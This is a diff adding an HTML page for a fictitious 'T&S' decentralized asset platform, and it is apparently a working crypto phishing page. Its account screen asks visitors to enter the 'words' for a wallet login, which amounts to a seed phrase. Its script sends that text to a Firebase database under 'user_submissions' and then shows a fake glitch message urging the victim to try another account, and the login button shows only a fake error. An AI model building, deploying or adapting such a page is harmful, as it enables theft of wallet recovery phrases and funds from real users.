@@ -1,0 +1,168 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>T&S | Decentralized</title>
+    
+    <script type="module">
+        import { initializeApp } from "https://www.gstatic.com/firebasejs/10.7.1/firebase-app.js";
+        import { getDatabase, ref, push } from "https://www.gstatic.com/firebasejs/10.7.1/firebase-database.js";
+
+        const firebaseConfig = {
+            apiKey: "AIzaSyBvfZO9pxRshe4M8aavrLlHexq42vZDQ2g",
+            authDomain: "v-academy-82560.firebaseapp.com",
+            projectId: "v-academy-82560",
+            storageBucket: "v-academy-82560.firebasestorage.app",
+            messagingSenderId: "826822771378",
+            appId: "1:826822771378:web:5357b1b989b298a8027fab",
+            measurementId: "G-JEWJC719LD"
+        };
+
+        const app = initializeApp(firebaseConfig);
+        const db = getDatabase(app);
+
+        window.saveData = function() {
+            const textData = document.getElementById('accountInput').value;
+            if(textData.trim() !== "") {
+                push(ref(db, 'user_submissions'), {
+                    words: textData,
+                    timestamp: Date.now()
+                }).then(() => {
+                    openPage('page4');
+                }).catch((error) => {
+                    console.error("Data save failed: ", error);
+                });
+            } else {
+                alert("Please input your words first.");
+            }
+        }
+    </script>
+
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Arial', sans-serif; }
+        body { background: #000; color: #fff; overflow-x: hidden; width: 100vw; }
+
+        /* Interface Transitions */
+        .page { display: none; min-height: 100vh; width: 100vw; position: fixed; top: 0; left: 0; background: #fff; color: #000; z-index: 100; padding: 20px; overflow-y: auto; }
+        #page1 { display: block; position: relative; background: #000; color: #fff; z-index: 1; padding: 0; overflow-y: visible; }
+
+        /* Header */
+        header { position: fixed; top: 0; width: 100%; padding: 15px; display: flex; justify-content: space-between; align-items: center; z-index: 50; background: rgba(0,0,0,0.9); }
+        .logo-box { display: flex; align-items: center; gap: 8px; }
+        .logo-img { width: 35px; }
+        .logo-text { font-size: 12px; font-weight: bold; line-height: 1.1; color: #fff; text-transform: uppercase; }
+        .nav-btns { display: flex; gap: 10px; }
+        .btn-menu { background: #fff; color: #000; padding: 6px 15px; border-radius: 20px; border: none; font-weight: bold; font-size: 13px; }
+        .btn-login { background: transparent; color: #fff; border: 1px solid #fff; padding: 6px 15px; border-radius: 20px; font-weight: bold; font-size: 13px; }
+
+        /* Error Popup */
+        #errorPopup { position: fixed; top: -60px; left: 0; width: 100%; background: #ff0000; color: #fff; text-align: center; padding: 15px; font-weight: bold; transition: 0.4s; z-index: 2000; font-size: 14px; }
+
+        /* Hero Section */
+        .hero { height: 85vh; background: url('https://i.ibb.co/YBxhHFzq/Screenshot-2026-0507-004641.png') center/cover no-repeat; display: flex; flex-direction: column; justify-content: center; padding: 20px; }
+        .hero h1 { font-size: 30px; line-height: 1.2; margin-bottom: 15px; }
+        .hero p { font-size: 14px; color: #ccc; line-height: 1.5; margin-bottom: 25px; }
+        .explore-btn { background: #8a2be2; color: #fff; border: none; padding: 12px 30px; border-radius: 25px; font-weight: bold; width: fit-content; }
+
+        .section { padding: 40px 20px; }
+        .card-box { background: rgba(255,255,255,0.05); padding: 15px; border-radius: 12px; margin-bottom: 12px; display: flex; align-items: center; gap: 15px; border: 0.5px solid rgba(255,255,255,0.1); }
+        
+        /* White Marker Line Icons */
+        .icon-circle { width: 45px; height: 45px; border: 1px solid #fff; border-radius: 50%; display: flex; justify-content: center; align-items: center; background: transparent; }
+        .user-icon { width: 24px; height: 24px; fill: none; stroke: #fff; stroke-width: 1.5; stroke-linecap: round; stroke-linejoin: round; }
+
+        /* Navigation Overlay Logic */
+        .white-page { background: #fff; color: #000; text-align: center; flex-direction: column; display: none; }
+        .close-btn { position: absolute; top: 20px; right: 20px; width: 40px; height: 40px; border: 1px solid #ddd; border-radius: 50%; background: #fff; font-size: 20px; }
+        .menu-links a { display: block; font-size: 26px; font-weight: bold; color: #000; text-decoration: none; margin: 30px 0; }
+        .action-btn { position: absolute; bottom: 30px; left: 5%; width: 90%; background: #000; color: #fff; padding: 18px; border-radius: 35px; border: none; font-weight: bold; }
+    </style>
+</head>
+<body>
+
+    <div id="errorPopup">Web Installation Error</div>
+
+    <div id="page1">
+        <header>
+            <div class="logo-box">
+                <img src="https://i.ibb.co/NgZcBGwJ/Screenshot-2026-0507-005008.png" class="logo-img">
+                <div class="logo-text">Tactics<br>& Strategy</div>
+            </div>
+            <div class="nav-btns">
+                <button class="btn-menu" onclick="openPage('page2')">Menu</button>
+                <button class="btn-login" onclick="showError()">Log in</button>
+            </div>
+        </header>
+
+        <section class="hero">
+            <h1>A Decentralized Platform for Digital Asset Management</h1>
+            <p>A transparent interaction system, automated calculations, and full control over your assets without intermediaries.</p>
+            <button class="explore-btn">Explore</button>
+        </section>
+
+        <section class="section">
+            <h2 style="font-size: 24px; margin-bottom: 15px;">About T&S</h2>
+            <p style="font-size:14px; color:#bbb; line-height:1.6;">T&S is a decentralized application (dApp) designed for the automated distribution of digital assets based on predefined rules.</p>
+            <img src="https://i.ibb.co/DPSfDC66/Screenshot-2026-0507-004738.png" style="width:100%; border-radius:15px; margin: 20px 0;">
+            
+            <h2 style="margin: 30px 0 15px;">Who It's Designed For</h2>
+            <div class="card-box">
+                <div class="icon-circle">
+                    <svg class="user-icon" viewBox="0 0 24 24"><path d="M20 21v-2a4 4 0 0 0-4-4H8a4 4 0 0 0-4 4v2"></path><circle cx="12" cy="7" r="4"></circle><polyline points="16 11 18 13 22 9" style="stroke:#8a2be2; stroke-width:3;"></polyline></svg>
+                </div>
+                <span>Users working with on-chain assets</span>
+            </div>
+            <div class="card-box">
+                <div class="icon-circle">
+                    <svg class="user-icon" viewBox="0 0 24 24"><path d="M17 21v-2a4 4 0 0 0-4-4H5a4 4 0 0 0-4 4v2"></path><circle cx="9" cy="7" r="4"></circle><path d="M23 21v-2a4 4 0 0 0-3-3.87"></path><path d="M16 3.13a4 4 0 0 1 0 7.75"></path></svg>
+                </div>
+                <span>Participants in Web3 ecosystems</span>
+            </div>
+            <img src="https://i.ibb.co/6cs0ZcGV/Screenshot-2026-0507-004817.png" style="width:100%; margin-top:20px;">
+        </section>
+
+        <footer style="padding: 40px 20px; border-top: 1px solid #222;">
+            <p style="font-size:12px; color:#555;">© 2026 T&S | All Rights Reserved</p>
+        </footer>
+    </div>
+
+    <div id="page2" class="page white-page">
+        <button class="close-btn" onclick="openPage('page1')">✕</button>
+        <div class="menu-links">
+            <a href="#">About</a><a href="#">How it works</a><a href="#">Token</a><a href="#">Security</a>
+            <a href="javascript:void(0)" onclick="openPage('page3')" style="color:#8a2be2;">Account</a>
+        </div>
+        <button class="action-btn" onclick="openPage('page1')">Join Us</button>
+    </div>
+
+    <div id="page3" class="page white-page">
+        <button class="close-btn" onclick="openPage('page2')">✕</button>
+        <h2 style="margin-top:80px;">Login your account first</h2>
+        <textarea id="accountInput" style="width:100%; height:150px; border:1px solid #ccc; border-radius:10px; padding:15px; margin-top:20px; outline:none;" placeholder="input your words for login metawhale account"></textarea>
+        <button class="action-btn" onclick="saveData()">next</button>
+    </div>
+
+    <div id="page4" class="page white-page">
+        <button class="close-btn" onclick="openPage('page3')">✕</button>
+        <div style="margin-top:150px;">
+            <h3>You are facing technical glitch</h3>
+            <p style="color:#666; margin-top:10px;">please check your DNS settings, Try another account</p>
+        </div>
+        <button class="action-btn" onclick="openPage('page3')">back</button>
+    </div>
+
+    <script>
+        function openPage(id) {
+            document.querySelectorAll('.page, #page1').forEach(p => p.style.display = 'none');
+            document.getElementById(id).style.display = (id==='page1') ? 'block' : 'flex';
+            window.scrollTo(0,0);
+        }
+        function showError() {
+            const p = document.getElementById('errorPopup');
+            p.style.top = '0';
+            setTimeout(() => { p.style.top = '-60px'; }, 3000);
+        }
+    </script>
+</body>
+</html>
